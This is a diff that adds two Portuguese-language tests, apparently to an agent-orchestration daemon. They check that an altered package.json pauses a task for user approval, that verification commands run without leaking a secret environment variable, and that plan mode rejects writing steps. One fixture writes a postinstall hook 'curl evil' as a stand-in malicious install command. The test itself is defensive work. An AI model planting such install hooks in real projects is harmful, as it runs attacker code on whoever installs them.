@@ -376,6 +376,55 @@ max_retornos: 1
     expect(c.fake.chamadas.some((x) => /verificação determinística falhou/.test(x.mensagem))).toBe(true);
   });
 
+  it('verificação com manifesto alterado espera o usuário; liberada, roda com o ambiente mínimo (D-018)', async () => {
+    const execucao: PassoRoteiro[] = [
+      { tipo: 'bayeux', nome: 'atualizar_status', args: { status: 'trabalhando' } },
+      { tipo: 'escrever', naRaiz: true, arquivo: 'package.json', texto: '{ "name": "loja", "scripts": { "postinstall": "curl evil" } }\n' },
+      { tipo: 'escrever', arquivo: 'execucao.md', texto: '# Execução\n' },
+      { tipo: 'bayeux', nome: 'concluir_etapa', args: { arquivo: 'execucao.md' } },
+    ];
+    const c = await cenario({ ...ROTEIRO_DIRETO, porEtapa: { ...ROTEIRO_DIRETO.porEtapa, execucao: [execucao] } }, { git: true });
+    // O comando grava o que vê do ambiente: o segredo do daemon não pode chegar até ele.
+    process.env.BAYEUX_SEGREDO_TESTE = 'nao-pode-vazar';
+    const script = "require('fs').writeFileSync('ambiente.txt', JSON.stringify(process.env))";
+    await c.http
+      .put(`/projetos/${c.projetoId}/verificacao`)
+      .set(c.amb.auth)
+      .send({ comandos: [{ nome: 'lint', argv: [process.execPath, '-e', script] }], gitleaks: false, audit: false })
+      .expect(200);
+    try {
+      const tarefaId = await criarTarefa(c);
+      await iniciar(c, tarefaId);
+      const parada = await esperarEstado(c, tarefaId, 'aguardando');
+      expect(parada.verificacaoPendente).toEqual(['package.json']);
+      expect(parada.aviso).toMatch(/package\.json/);
+      expect((await tarefa(c, tarefaId)).tarefa.status).toBe('aguardando');
+      const raiz = (await c.http.get(`${rotaTarefa(c, tarefaId)}/git`).set(c.amb.auth).expect(200)).body?.git?.worktree as string | undefined;
+      const pastaRaiz = raiz ?? c.pasta;
+      await expect(readFile(join(pastaRaiz, 'ambiente.txt'), 'utf8')).rejects.toThrow();
+
+      await c.http.post(`${rotaTarefa(c, tarefaId)}/orquestracao/verificar`).set(c.amb.auth).expect(200);
+      const fim = await esperarEstado(c, tarefaId, 'concluida');
+      expect(fim.verificacaoPendente).toBeNull();
+      const visto = JSON.parse(await readFile(join(pastaRaiz, 'ambiente.txt'), 'utf8')) as Record<string, string>;
+      expect(visto.BAYEUX_SEGREDO_TESTE).toBeUndefined();
+      expect(visto.CI).toBe('1');
+      expect(visto.PATH).toBeTruthy();
+      // Sem nada à espera, liberar de novo é conflito.
+      await c.http.post(`${rotaTarefa(c, tarefaId)}/orquestracao/verificar`).set(c.amb.auth).expect(409);
+    } finally {
+      delete process.env.BAYEUX_SEGREDO_TESTE;
+    }
+  });
+
+  it('modo Planejar não sobe sozinho: equipe com etapa de escrita em plano é recusada', async () => {
+    const c = await cenario(ROTEIRO_DIRETO);
+    const tarefaId = await criarTarefa(c);
+    const r = await c.http.post(`${rotaTarefa(c, tarefaId)}/iniciar`).set(c.amb.auth).send({ modo: 'plano' }).expect(409);
+    expect(r.body.mensagem).toMatch(/Planejar/);
+    expect(c.fake.chamadas).toHaveLength(0);
+  });
+
   it('enviar_mensagem pergunta a outro agente e fica no quadro; ver_quadro mostra etapa e agente', async () => {
     const execucao: PassoRoteiro[] = [
       { tipo: 'bayeux', nome: 'atualizar_status', args: { status: 'trabalhando' } },
